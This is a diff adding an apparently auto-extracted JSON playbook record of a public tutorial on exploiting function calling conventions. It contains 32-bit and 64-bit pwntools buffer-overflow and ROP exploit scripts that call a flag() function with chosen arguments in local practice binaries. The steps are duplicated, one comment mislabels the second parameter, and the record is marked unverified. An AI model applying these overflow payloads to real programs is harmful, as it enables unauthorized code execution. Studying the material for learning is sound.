@@ -1,0 +1,157 @@
+{
+  "id": "ir0nstone-cybersec-notes-27ce3b491f28",
+  "technique_id": "TECH-87AEA1FB094D845F",
+  "name": "Exploiting Calling Conventions",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "The program expects the stack to be laid out like this before executing the function: So why don't we provide it like that? As well as the function, we also pass the return address and the parameters. Everything after the address of flag() will be part of the stack frame for the next function as it is expected to be there - just instead of using push instructions we just overwrote them manually.",
+  "concept": "The program expects the stack to be laid out like this before executing the function: So why don't we provide it like that? As well as the function, we also pass the return address and the parameters. Everything after the address of flag() will be part of the stack frame for the next function as it is expected to be there - just instead of using push instructions we just overwrote them manually.",
+  "objective": "Reproduce the documented solution for Exploiting Calling Conventions and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "32-bit",
+    "64-bit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/return-oriented-programming/exploiting-calling-conventions.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/return-oriented-programming/exploiting-calling-conventions.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:12.016681+00:00",
+    "content_sha256": "b18c64d79407667115fa2e44f303b5bafe9edff985e7901209cf68b4fcd46c24",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "6d73878c5241570ed0cabf37b1b9bb4a53e7f2255ce50d661e34ea978b7385cd",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/return-oriented-programming/exploiting-calling-conventions.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/return-oriented-programming/exploiting-calling-conventions.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:12.016697+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Exploiting Calling Conventions",
+      "buffer_overflow",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "32-bit",
+      "phase": "analysis",
+      "title": "32-bit",
+      "action": "The program expects the stack to be laid out like this before executing the function: So why don't we provide it like that? As well as the function, we also pass the return address and the parameters. Everything after the address of flag() will be part of the stack frame for the next function as it is expected to be there - just instead of using push instructions we just overwrote them manually.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\npayload = b'A' * 52            # Padding up to EIP\npayload += p32(0x080491c7)     # Address of flag()\npayload += p32(0x0)            # Return address - don't care if crashes when done\npayload += p32(0xdeadc0de)     # First parameter\npayload += p32(0xc0ded00d)     # Second parameter\n\nlog.info(p.clean())\np.sendline(payload)\nlog.info(p.clean())",
+      "language": "python",
+      "tool": "",
+      "expected": "return address and the parameters.",
+      "next_step": "64-bit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "64-bit",
+      "phase": "analysis",
+      "title": "64-bit",
+      "action": "Same logic, except we have to utilise the gadgets we talked about previously to fill the required registers \\(in this case rdi and rsi as we have two parameters\\). We have to fill the registers _before_ the function is called",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-64')\n\nPOP_RDI, POP_RSI_R15 = 0x4011fb, 0x4011f9\n\npayload = b'A' * 56            # Padding\npayload += p64(POP_RDI)        # pop rdi; ret\npayload += p64(0xdeadc0de)     # value into rdi -> first param\npayload += p64(POP_RSI_R15)    # pop rsi; pop r15; ret\npayload += p64(0xc0ded00d)     # value into rsi -> first param\npayload += p64(0x0)            # value into r15 -> not important\npayload += p64(0x40116f)       # Address of flag()\npayload += p64(0x0)\n\nlog.info(p.clean())\np.sendline(payload)\nlog.info(p.clean())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "32-bit",
+      "phase": "analysis",
+      "title": "32-bit",
+      "action": "The program expects the stack to be laid out like this before executing the function: So why don't we provide it like that? As well as the function, we also pass the return address and the parameters. Everything after the address of flag() will be part of the stack frame for the next function as it is expected to be there - just instead of using push instructions we just overwrote them manually.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-32')\n\npayload = b'A' * 52            # Padding up to EIP\npayload += p32(0x080491c7)     # Address of flag()\npayload += p32(0x0)            # Return address - don't care if crashes when done\npayload += p32(0xdeadc0de)     # First parameter\npayload += p32(0xc0ded00d)     # Second parameter\n\nlog.info(p.clean())\np.sendline(payload)\nlog.info(p.clean())",
+      "language": "python",
+      "tool": "",
+      "expected": "return address and the parameters.",
+      "next_step": "64-bit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "64-bit",
+      "phase": "analysis",
+      "title": "64-bit",
+      "action": "Same logic, except we have to utilise the gadgets we talked about previously to fill the required registers \\(in this case rdi and rsi as we have two parameters\\). We have to fill the registers _before_ the function is called",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\np = process('./vuln-64')\n\nPOP_RDI, POP_RSI_R15 = 0x4011fb, 0x4011f9\n\npayload = b'A' * 56            # Padding\npayload += p64(POP_RDI)        # pop rdi; ret\npayload += p64(0xdeadc0de)     # value into rdi -> first param\npayload += p64(POP_RSI_R15)    # pop rsi; pop r15; ret\npayload += p64(0xc0ded00d)     # value into rsi -> first param\npayload += p64(0x0)            # value into r15 -> not important\npayload += p64(0x40116f)       # Address of flag()\npayload += p64(0x0)\n\nlog.info(p.clean())\np.sendline(payload)\nlog.info(p.clean())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:12.285092+00:00",
+  "updated_at": "2026-11-26T11:51:12.285110+00:00"
+}
